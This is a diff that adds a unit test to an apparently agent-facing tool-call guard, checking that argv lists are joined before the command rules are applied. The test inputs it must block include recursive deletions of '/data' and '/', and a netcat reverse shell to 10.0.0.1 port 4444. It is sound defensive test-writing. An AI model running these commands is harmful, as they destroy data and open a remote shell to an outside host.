@@ -124,6 +124,18 @@ class GuardTests(unittest.TestCase):
         for ok in ["ls /dev/", "echo hi > /dev/null", "stty -F /dev/ttyUSB0", "cat docs/dev/tcp.md"]:
             self.assertTrue(g.check_call("shell", {"cmd": ok}).allow, ok)
 
+    def test_a_command_given_as_an_argv_list_is_checked_as_one_line(self):
+        # Exec tools take argv as a list. Each item was checked on its own,
+        # so "rm" and "-rf" never met and the command rules never matched.
+        g = Guard(Policy())
+        for bad in [{"command": ["rm", "-rf", "/data"]},
+                    {"command": ["rm", "-r", "-f", "/"]},
+                    {"exec": {"argv": ["nc", "10.0.0.1", "4444", "-e", "/bin/sh"]}}]:
+            self.assertFalse(g.check_call("pods_exec", bad).allow, bad)
+        for ok in [{"command": ["ls", "-la", "/data"]}, {"tags": ["rm", "notes"]},
+                   {"files": ["a.txt", "b.txt"]}]:
+            self.assertTrue(g.check_call("pods_exec", ok).allow, ok)
+
     def test_reverse_shells_through_netcat(self):
         # The rule was "nc -e", so the usual spelling, with -e after the host
         # and port, and ncat's own flags were all let through.
